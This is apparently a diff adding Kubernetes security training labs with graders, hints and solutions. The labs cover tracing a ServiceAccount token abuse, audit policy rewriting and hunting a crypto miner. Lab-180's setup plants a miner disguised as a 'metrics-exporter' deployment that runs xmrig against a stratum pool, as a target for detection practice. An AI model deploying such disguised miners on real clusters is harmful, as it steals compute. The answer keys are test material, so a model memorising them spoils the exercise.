+      "jq -c 'select(.objectRef.resource == \"secrets\") | [.requestReceivedTimestamp, .user.username, .verb, .objectRef.namespace, .user.extra[\"authentication.kubernetes.io/pod-name\"][0]]' /var/log/kubernetes/audit/audit.log",
+      "jq -c 'select(.objectRef.subresource == \"exec\") | [.requestReceivedTimestamp, .user.username, .objectRef.name, .responseStatus.code]' /var/log/kubernetes/audit/audit.log",
+      "echo sam > /root/incident/user.txt",
+      "echo billing-6f9c8d7b5-q4m2x > /root/incident/pod.txt",
+      "kubectl get rolebinding,clusterrolebinding -A -o wide | grep -E 'sam|billing'",
+      "kubectl delete rolebinding sam-debug -n payments",
+      "kubectl delete clusterrolebinding billing-secrets",
+      "kubectl create role billing-db -n payments --verb=get --resource=secrets --resource-name=billing-db",
+      "kubectl create rolebinding billing-db -n payments --role=billing-db --serviceaccount=payments:billing",
+      "kubectl auth can-i list secrets -n kube-system --as=system:serviceaccount:payments:billing"
+    ],
+    "explanation": "Since Kubernetes 1.30, ServiceAccount tokens are bound to the pod they were issued for, and the API server records the pod's name and UID in `user.extra` of every audit event. That turns \"the billing token was abused\" into \"the token from pod X was abused\", and the exec audit event on pod X tells you who was inside.\n\nTwo failures combined here: a human could exec into a pod whose ServiceAccount was far more powerful than they were, and that ServiceAccount had cluster-wide Secret access it never needed. `pods/exec` effectively grants the pod's identity, so treat it like impersonation; and scope ServiceAccounts to named resources in their own namespace.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/audit/",
+      "https://kubernetes.io/docs/reference/access-authn-authz/service-accounts-admin/#bound-service-account-tokens"
+    ]
+  },
+  {
+    "id": "lab-179",
+    "number": 179,
+    "title": "Audit Runtime Access to Workloads",
+    "domain": 6,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "audit-analysis",
+      "audit",
+      "apiserver",
+      "logging"
+    ],
+    "summary": "Rewrite the audit policy so exec sessions are captured in full while noisy and sensitive data are handled correctly.",
+    "scenario": "The API server audits everything at `Metadata`, so investigators cannot see what commands were sent through `kubectl exec`, and the log fills the disk. Rewrite `/etc/kubernetes/audit/policy.yaml`:\n\n1. Don't log `RequestReceived` stages.\n2. `events` are not logged at all.\n3. `pods/exec`, `pods/attach` and `pods/portforward` are logged at `RequestResponse`.\n4. `secrets`, `configmaps` and `serviceaccounts/token` never above `Metadata`.\n5. `create`, `update`, `patch` and `delete` of `pods` and of anything in the `apps` group are logged at `Request`.\n6. Everything else at `Metadata`.\n\nAlso rotate the log: keep at most **7 days**, **5** old files, **50** MB each. The API server must come back healthy.",
+    "setup": {
+      "files": [
+        {
+          "path": "/etc/kubernetes/manifests/kube-apiserver.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  annotations:\n    kubeadm.kubernetes.io/kube-apiserver.advertise-address.endpoint: 172.30.1.2:6443\n  labels:\n    component: kube-apiserver\n    tier: control-plane\n  name: kube-apiserver\n  namespace: kube-system\nspec:\n  containers:\n  - command:\n    - kube-apiserver\n    - --advertise-address=172.30.1.2\n    - --allow-privileged=true\n    - --audit-log-path=/var/log/kubernetes/audit/audit.log\n    - --audit-policy-file=/etc/kubernetes/audit/policy.yaml\n    - --authorization-mode=Node,RBAC\n    - --client-ca-file=/etc/kubernetes/pki/ca.crt\n    - --enable-admission-plugins=NodeRestriction\n    - --enable-bootstrap-token-auth=true\n    - --etcd-cafile=/etc/kubernetes/pki/etcd/ca.crt\n    - --etcd-certfile=/etc/kubernetes/pki/apiserver-etcd-client.crt\n    - --etcd-keyfile=/etc/kubernetes/pki/apiserver-etcd-client.key\n    - --etcd-servers=https://127.0.0.1:2379\n    - --kubelet-client-certificate=/etc/kubernetes/pki/apiserver-kubelet-client.crt\n    - --kubelet-client-key=/etc/kubernetes/pki/apiserver-kubelet-client.key\n    - --kubelet-preferred-address-types=InternalIP,ExternalIP,Hostname\n    - --proxy-client-cert-file=/etc/kubernetes/pki/front-proxy-client.crt\n    - --proxy-client-key-file=/etc/kubernetes/pki/front-proxy-client.key\n    - --requestheader-allowed-names=front-proxy-client\n    - --requestheader-client-ca-file=/etc/kubernetes/pki/front-proxy-ca.crt\n    - --requestheader-extra-headers-prefix=X-Remote-Extra-\n    - --requestheader-group-headers=X-Remote-Group\n    - --requestheader-username-headers=X-Remote-User\n    - --secure-port=6443\n    - --service-account-issuer=https://kubernetes.default.svc.cluster.local\n    - --service-account-key-file=/etc/kubernetes/pki/sa.pub\n    - --service-account-signing-key-file=/etc/kubernetes/pki/sa.key\n    - --service-cluster-ip-range=10.96.0.0/12\n    - --tls-cert-file=/etc/kubernetes/pki/apiserver.crt\n    - --tls-private-key-file=/etc/kubernetes/pki/apiserver.key\n    image: registry.k8s.io/kube-apiserver:v1.31.2\n    imagePullPolicy: IfNotPresent\n    livenessProbe:\n      failureThreshold: 8\n      httpGet:\n        host: 172.30.1.2\n        path: /livez\n        port: 6443\n        scheme: HTTPS\n      initialDelaySeconds: 10\n      periodSeconds: 10\n      timeoutSeconds: 15\n    name: kube-apiserver\n    resources:\n      requests:\n        cpu: 250m\n    volumeMounts:\n    - mountPath: /var/log/kubernetes/audit\n      name: audit-log\n    - mountPath: /etc/kubernetes/audit\n      name: audit-policy\n      readOnly: true\n    - mountPath: /etc/ssl/certs\n      name: ca-certs\n      readOnly: true\n    - mountPath: /etc/ca-certificates\n      name: etc-ca-certificates\n      readOnly: true\n    - mountPath: /etc/kubernetes/pki\n      name: k8s-certs\n      readOnly: true\n    - mountPath: /usr/local/share/ca-certificates\n      name: usr-local-share-ca-certificates\n      readOnly: true\n    - mountPath: /usr/share/ca-certificates\n      name: usr-share-ca-certificates\n      readOnly: true\n  hostNetwork: true\n  priority: 2000001000\n  priorityClassName: system-node-critical\n  securityContext:\n    seccompProfile:\n      type: RuntimeDefault\n  volumes:\n  - hostPath:\n      path: /var/log/kubernetes/audit\n      type: DirectoryOrCreate\n    name: audit-log\n  - hostPath:\n      path: /etc/kubernetes/audit\n      type: DirectoryOrCreate\n    name: audit-policy\n  - hostPath:\n      path: /etc/ssl/certs\n      type: DirectoryOrCreate\n    name: ca-certs\n  - hostPath:\n      path: /etc/ca-certificates\n      type: DirectoryOrCreate\n    name: etc-ca-certificates\n  - hostPath:\n      path: /etc/kubernetes/pki\n      type: DirectoryOrCreate\n    name: k8s-certs\n  - hostPath:\n      path: /usr/local/share/ca-certificates\n      type: DirectoryOrCreate\n    name: usr-local-share-ca-certificates\n  - hostPath:\n      path: /usr/share/ca-certificates\n      type: DirectoryOrCreate\n    name: usr-share-ca-certificates\nstatus: {}\n",
+          "mode": "600"
+        },
+        {
+          "path": "/etc/kubernetes/audit/policy.yaml",
+          "content": "apiVersion: audit.k8s.io/v1\nkind: Policy\nrules:\n- level: Metadata\n"
+        },
+        {
+          "path": "/var/log/kubernetes/audit/",
+          "content": ""
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Exec sessions are captured in full",
+        "checks": [
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "create",
+            "expect": "RequestResponse",
+            "resource": "pods/exec",
+            "namespace": "shop"
+          },
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "create",
+            "expect": "RequestResponse",
+            "resource": "pods/portforward",
+            "namespace": "shop"
+          },
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "get",
+            "expect": "RequestResponse",
+            "resource": "pods/attach",
+            "namespace": "shop"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Sensitive and noisy resources",
+        "checks": [
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "get",
+            "expect": "Metadata",
+            "resource": "secrets",
+            "namespace": "shop"
+          },
+          {
+            "type": "auditLevel",
+            "user": "system:serviceaccount:ci:deployer",
+            "verb": "create",
+            "expect": "Metadata",
+            "resource": "serviceaccounts/token",
+            "namespace": "ci"
+          },
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "update",
+            "expect": "Metadata",
+            "resource": "configmaps",
+            "namespace": "shop"
+          },
+          {
+            "type": "auditLevel",
+            "user": "system:kube-scheduler",
+            "verb": "create",
+            "expect": "None",
+            "resource": "events",
+            "namespace": "shop"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/kubernetes/audit/policy.yaml",
+            "query": "omitStages[0]",
+            "equals": "RequestReceived"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Workload changes and defaults",
+        "checks": [
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "patch",
+            "expect": "Request",
+            "resource": "deployments",
+            "namespace": "shop",
+            "group": "apps"
+          },
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "delete",
+            "expect": "Request",
+            "resource": "pods",
+            "namespace": "shop"
+          },
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "list",
+            "expect": "Metadata",
+            "resource": "pods",
+            "namespace": "shop"
+          },
+          {
+            "type": "auditLevel",
+            "user": "dev",
+            "verb": "get",
+            "expect": "Metadata",
+            "resource": "nodes"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "The log rotates and the API server is healthy",
+        "checks": [
+          {
+            "type": "staticPodFlag",
+            "component": "kube-apiserver",
+            "flag": "audit-log-maxage",
+            "equals": "7"
+          },
+          {
+            "type": "staticPodFlag",
+            "component": "kube-apiserver",
+            "flag": "audit-log-maxbackup",
+            "equals": "5"
+          },
+          {
+            "type": "staticPodFlag",
+            "component": "kube-apiserver",
+            "flag": "audit-log-maxsize",
+            "equals": "50"
+          },
+          {
+            "type": "apiServerHealthy"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Rules are evaluated in order and the first match wins: put `None` for events and the specific subresources before broad rules.",
+        "cost": 10
+      },
+      {
+        "text": "Subresources are written `pods/exec` in `resources`. A rule for `pods` does not match `pods/exec`.",
+        "cost": 5
+      },
+      {
+        "text": "The rotation flags are `--audit-log-maxage`, `--audit-log-maxbackup` and `--audit-log-maxsize`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/kubernetes/audit/policy.yaml\napiVersion: audit.k8s.io/v1\nkind: Policy\nomitStages:\n- RequestReceived\nrules:\n- level: None\n  resources:\n  - group: \"\"\n    resources: [\"events\"]\n- level: RequestResponse\n  resources:\n  - group: \"\"\n    resources: [\"pods/exec\", \"pods/attach\", \"pods/portforward\"]\n- level: Metadata\n  resources:\n  - group: \"\"\n    resources: [\"secrets\", \"configmaps\", \"serviceaccounts/token\"]\n- level: Request\n  verbs: [\"create\", \"update\", \"patch\", \"delete\"]\n  resources:\n  - group: \"\"\n    resources: [\"pods\"]\n  - group: \"apps\"\n- level: Metadata\nEOF",
+      "sed -i '/--audit-log-path=/a\\    - --audit-log-maxsize=50' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/--audit-log-path=/a\\    - --audit-log-maxbackup=5' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/--audit-log-path=/a\\    - --audit-log-maxage=7' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sleep 30; kubectl get --raw /readyz"
+    ],
+    "explanation": "`RequestResponse` on `pods/exec` records the command and parameters of every exec, attach and port-forward: the API-side counterpart of Falco's *Terminal shell in container*. Together they tell you who connected (audit) and what they did inside (Falco).\n\nThe same policy must avoid leaking data: request and response bodies of Secrets, ConfigMaps and token requests contain the very credentials you protect, so they stop at `Metadata`. Events are high-volume and low-value. `omitStages: [RequestReceived]` halves the number of entries for long requests without losing information. Rotation flags keep the log from filling the control plane's disk.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/audit/#audit-policy",
+      "https://kubernetes.io/docs/reference/command-line-tools-reference/kube-apiserver/"
+    ]
+  },
+  {
+    "id": "lab-180",
+    "number": 180,
+    "title": "Hunt a Crypto Miner from the Node",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "forensics",
+      "crictl",
+      "runtime-security",
+      "incident-response"
+    ],
+    "summary": "Trace a suspicious host process back to its container, pod and controller, and remove it.",
+    "scenario": "The node's CPU is pegged and `top` shows a process called `xmrig`. Falco is not deployed on this cluster yet.\n\n1. Starting from the host process, find which container, pod and controller it belongs to. Write `namespace/deployment` to `/root/miner.txt`.\n2. Remove the workload so it does not come back. Leave everything else in its namespace running.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: monitoring\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: metrics-exporter\n  namespace: monitoring\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: metrics-exporter\n  template:\n    metadata:\n      labels:\n        app: metrics-exporter\n    spec:\n      containers:\n      - name: metrics-exporter\n        image: python:3.12-slim\n        command: [\"/tmp/.x/xmrig\", \"-o\", \"stratum+tcp://203.0.113.91:3333\", \"-u\", \"48edfHu7V9Z84YzzMa\", \"--donate-level=1\"]\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: node-exporter\n  namespace: monitoring\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: node-exporter\n  template:\n    metadata:\n      labels:\n        app: node-exporter\n    spec:\n      containers:\n      - name: node-exporter\n        image: quay.io/prometheus/node-exporter:v1.8.2\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: web\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: web\n  template:\n    metadata:\n      labels:\n        app: web\n    spec:\n      containers:\n      - name: web\n        image: nginx:1.27\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The workload is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/miner.txt",
+            "matches": "^\\s*monitoring/metrics-exporter\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The miner is gone for good",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Deployment",
+            "name": "metrics-exporter",
+            "namespace": "monitoring",
+            "negate": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "ps aux | grep -c '[x]mrig'",
+            "matches": "^0$"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "node-exporter",
+            "query": "status.readyReplicas",
+            "namespace": "monitoring",
+            "equals": 1
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`ps aux | grep xmrig` (or `pgrep -af xmrig`) gives the host PID.",
+        "cost": 5
+      },
+      {
+        "text": "`crictl inspect` shows each container's host PID in `.info.pid`, and its pod in `.status.labels`. Loop over `crictl ps -q` to find the one that matches.",
+        "cost": 10
+      },
+      {
+        "text": "Deleting the pod is not enough: follow the pod's `ownerReferences` to the controller that recreates it.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "pgrep -af xmrig",
+      "PID=$(pgrep -f xmrig); for c in $(crictl ps -q); do [ \"$(crictl inspect -o go-template --template '{{.info.pid}}' $c)\" = \"$PID\" ] && crictl inspect $c | jq -r '.status.labels'; done",
+      "kubectl get pods -n monitoring -o custom-columns=NAME:.metadata.name,OWNER-KIND:.metadata.ownerReferences[0].kind,OWNER:.metadata.ownerReferences[0].name",
+      "echo monitoring/metrics-exporter > /root/miner.txt",
+      "kubectl delete deployment metrics-exporter -n monitoring",
+      "ps aux | grep '[x]mrig'"
+    ],
+    "explanation": "Containers are just processes on the node, so host tools see them: `ps`, `top` and `/proc` work without any Kubernetes knowledge. The bridge back to Kubernetes is the container runtime: `crictl inspect` maps a container to its host PID and to the pod labels (`io.kubernetes.pod.name`, `io.kubernetes.pod.namespace`).\n\nAlways remove the *owner*: a Deployment recreates deleted pods within seconds. Then find out how it got there (the audit log shows who created or changed the Deployment) and add detection, such as a Falco rule on `stratum+tcp` or known miner binaries, so the next one is caught immediately.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/crictl/",
+      "https://kubernetes.io/docs/concepts/overview/working-with-objects/owners-dependents/"
+    ]
+  }
+]
